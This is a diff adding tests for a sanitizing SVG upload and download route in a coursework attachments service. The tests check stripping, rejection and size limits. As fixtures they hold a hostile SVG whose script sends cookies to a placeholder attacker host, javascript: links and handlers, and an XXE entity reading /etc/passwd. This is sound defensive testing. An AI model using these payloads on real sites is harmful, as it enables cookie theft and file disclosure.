@@ -49,7 +49,27 @@ afterEach(async () => {
 
 type AttachmentRow = { id: string; storageRef: string; sha256: string };
 
-async function fixture() {
+type Sizes = NonNullable<Parameters<typeof createAttachmentRoutes>[2]>;
+
+/** A faculty image limit of `maxBytes` for every work, or a reader that cannot tell. */
+const imageLimit = (maxBytes: number | "unavailable"): Sizes => ({
+  forDocument: () => Promise.resolve("unavailable"),
+  forImage: () =>
+    Promise.resolve(
+      maxBytes === "unavailable"
+        ? "unavailable"
+        : {
+            kind: "image",
+            maxBytes,
+            ceilingBytes: 5 * 1024 * 1024,
+            configuredBytes: maxBytes,
+            source: "work_type",
+            capped: false,
+          },
+    ),
+});
+
+async function fixture(sizes?: Sizes) {
   const root = await mkdtemp(join(tmpdir(), "ductura-attachments-"));
   directory = root;
   const env: NodeJS.ProcessEnv = {};
@@ -104,13 +124,17 @@ async function fixture() {
     port: 0,
     databases: createDatabases(),
     layers: createLayers({ expectedOrigin: ORIGIN }),
-    routes: createAttachmentRoutes(createAttachments(withActor, { put, read }), {
-      currentActor,
-      currentActorWithInstitution: async (token) => ({
-        ...(await currentActor(token)),
-        institutionSlug: null,
-      }),
-    }),
+    routes: createAttachmentRoutes(
+      createAttachments(withActor, { put, read }),
+      {
+        currentActor,
+        currentActorWithInstitution: async (token) => ({
+          ...(await currentActor(token)),
+          institutionSlug: null,
+        }),
+      },
+      sizes,
+    ),
   });
   const api = `http://127.0.0.1:${running.port}/api/v1`;
   return {
@@ -122,7 +146,24 @@ async function fixture() {
       }),
     download: (token: string) =>
       fetch(`${api}/work-attachments/${ATTACHMENT}`, { headers: { cookie: cookie(token) } }),
+    uploadSvg: (svg: string | Buffer, token = OWNER) =>
+      fetch(`${api}/student/assignments/${ASSIGNMENT}/attachments/svg`, {
+        method: "POST",
+        headers: { origin: ORIGIN, cookie: cookie(token), "content-type": "application/json" },
+        body: JSON.stringify({ svgBase64: Buffer.from(svg).toString("base64") }),
+      }),
+    downloadSvg: (token: string) =>
+      fetch(`${api}/work-attachments/${ATTACHMENT}/svg`, { headers: { cookie: cookie(token) } }),
     corrupt: () => writeFile(join(root, saved!.storageRef), "damaged bytes"),
+    /** Stored bytes that did not come through the sanitizer, with a matching record. */
+    plant: async (bytes: Buffer) => {
+      await writeFile(join(root, saved!.storageRef), bytes);
+      saved = {
+        ...saved!,
+        sha256: createHash("sha256").update(bytes).digest("hex"),
+        byteSize: bytes.length,
+      } as AttachmentRow;
+    },
     put,
     read,
   };
@@ -225,5 +266,107 @@ it("refuses a malformed JPEG with the same error before storage I/O", async () =
     expect(answer.status).toBe(notImage.status);
     expect(await answer.json()).toEqual(refusal);
   }
+  expect(put).not.toHaveBeenCalled();
+});
+
+// SLIKA-SVG-SRV: invented drawings; the hostile parts are the usual SVG attack forms.
+const HOSTILE_SVG =
+  '<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="40" height="20">' +
+  '<script>fetch("https://evil.invalid/?c="+document.cookie)</script>' +
+  '<foreignObject><iframe xmlns="http://www.w3.org/1999/xhtml" src="javascript:alert(1)"/></foreignObject>' +
+  '<image href="https://evil.invalid/track.png"/>' +
+  '<rect width="10" height="10" fill="url(https://evil.invalid/p#g)" onload="alert(1)"/>' +
+  '<a xlink:href="javascript:alert(1)"><circle r="3" fill="#123456"/></a></svg>';
+const CLEAN_SVG =
+  '<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20">' +
+  '<rect width="10" height="10"/><circle r="3" fill="#123456"/></svg>';
+
+it("stores only the sanitized SVG, answers what was left out and reads it on the SVG route", async () => {
+  const { uploadSvg, downloadSvg, download, put } = await fixture();
+  const answer = await uploadSvg(HOSTILE_SVG);
+  const clean = Buffer.from(CLEAN_SVG);
+  const metadata = {
+    attachmentId: ATTACHMENT,
+    attachmentSha256: createHash("sha256").update(clean).digest("hex"),
+    mediaType: "image/svg+xml",
+    byteSize: clean.length,
+    pixelWidth: 40,
+    pixelHeight: 20,
+  };
+  expect(answer.status).toBe(200);
+  expect(await answer.json()).toEqual({ ...metadata, created: true, removedParts: 6 });
+  expect(put.mock.calls[0]![1].equals(clean)).toBe(true);
+  // The clean file again is the same attachment; nothing more is left out.
+  expect(await (await uploadSvg(CLEAN_SVG)).json()).toEqual({
+    ...metadata,
+    created: false,
+    removedParts: 0,
+  });
+  expect(put).toHaveBeenCalledTimes(1);
+  for (const token of [OWNER, READER]) {
+    const read = await downloadSvg(token);
+    expect(read.headers.get("cache-control")).toBe("no-store");
+    expect(await read.json()).toEqual({ ...metadata, svgBase64: clean.toString("base64") });
+  }
+  // The PNG/JPEG route never hands an SVG to a client or the export.
+  expect((await download(OWNER)).status).toBe(404);
+  expect((await downloadSvg(UNRELATED)).status).toBe(404);
+  expect((await downloadSvg(ENDED)).status).toBe(401);
+});
+
+it("never serves stored SVG bytes the sanitizer would change, even with a matching record", async () => {
+  const { uploadSvg, downloadSvg, plant } = await fixture();
+  expect((await uploadSvg(CLEAN_SVG)).status).toBe(200);
+  await plant(Buffer.from(HOSTILE_SVG));
+  const answer = await downloadSvg(OWNER);
+  expect(answer.status).toBe(503);
+  expect(await answer.text()).not.toContain("script");
+});
+
+it("reads no PNG on the SVG route", async () => {
+  const { upload, downloadSvg } = await fixture();
+  expect((await upload(PNG)).status).toBe(200);
+  expect((await downloadSvg(OWNER)).status).toBe(404);
+});
+
+it("refuses an SVG that cannot be read whole, a DTD, a PNG and more than 512 KiB before storage I/O", async () => {
+  const { uploadSvg, put } = await fixture();
+  for (const sent of [
+    "<svg>",
+    '<!DOCTYPE svg [<!ENTITY x SYSTEM "file:///etc/passwd">]><svg xmlns="http://www.w3.org/2000/svg">&x;</svg>',
+    '<html xmlns="http://www.w3.org/1999/xhtml"><script>alert(1)</script></html>',
+    Buffer.from(PNG, "base64"),
+  ]) {
+    expect((await uploadSvg(sent)).status).toBe(422);
+  }
+  expect((await uploadSvg(Buffer.alloc(512 * 1024 + 1, 0x20))).status).toBe(413);
+  expect((await uploadSvg(CLEAN_SVG, READER)).status).toBe(404);
+  expect((await uploadSvg(CLEAN_SVG, ENDED)).status).toBe(401);
+  expect(put).not.toHaveBeenCalled();
+});
+
+it("refuses with 413 an SVG whose sanitized bytes are one over the faculty's image limit", async () => {
+  const clean = Buffer.from(CLEAN_SVG);
+  const { uploadSvg, put } = await fixture(imageLimit(clean.length - 1));
+  expect((await uploadSvg(HOSTILE_SVG)).status).toBe(413);
+  expect(put).not.toHaveBeenCalled();
+});
+
+it("stores an SVG whose sanitized bytes are exactly the faculty's limit, though more was sent", async () => {
+  const clean = Buffer.from(CLEAN_SVG);
+  expect(Buffer.byteLength(HOSTILE_SVG)).toBeGreaterThan(clean.length);
+  const { uploadSvg, put } = await fixture(imageLimit(clean.length));
+  expect((await uploadSvg(HOSTILE_SVG)).status).toBe(200);
+  expect(put.mock.calls[0]![1].equals(clean)).toBe(true);
+});
+
+it("keeps 512 KiB as the SVG bound when the faculty allows more", async () => {
+  const { uploadSvg } = await fixture(imageLimit(5 * 1024 * 1024));
+  expect((await uploadSvg(Buffer.alloc(512 * 1024 + 1, 0x20))).status).toBe(413);
+});
+
+it("answers 503 and stores nothing when the faculty's limit cannot be read", async () => {
+  const { uploadSvg, put } = await fixture(imageLimit("unavailable"));
+  expect((await uploadSvg(CLEAN_SVG)).status).toBe(503);
   expect(put).not.toHaveBeenCalled();
 });
